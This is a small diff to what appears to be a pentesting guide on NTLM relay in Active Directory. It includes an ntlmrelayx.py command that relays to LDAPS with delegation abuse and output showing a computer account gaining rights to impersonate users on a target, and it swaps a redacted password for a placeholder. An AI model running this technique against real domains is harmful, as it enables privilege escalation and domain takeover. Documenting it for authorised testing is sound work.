@@ -182,7 +182,7 @@ ntlmrelayx.py -t ldaps://DC_IP --delegate-access --escalate-user YOURCOMPUTER$
 
 ```
 [*] Attempting to create computer in: CN=Computers,DC=domain,DC=local
-[*] Adding new computer with username: YOURCOMPUTER$ and password: <REDACTED>
+[*] Adding new computer with username: YOURCOMPUTER$ and password: RANDOM_PASS
 [*] Delegation rights modified successfully!
 [*] YOURCOMPUTER$ can now impersonate users on TARGET$
 ```
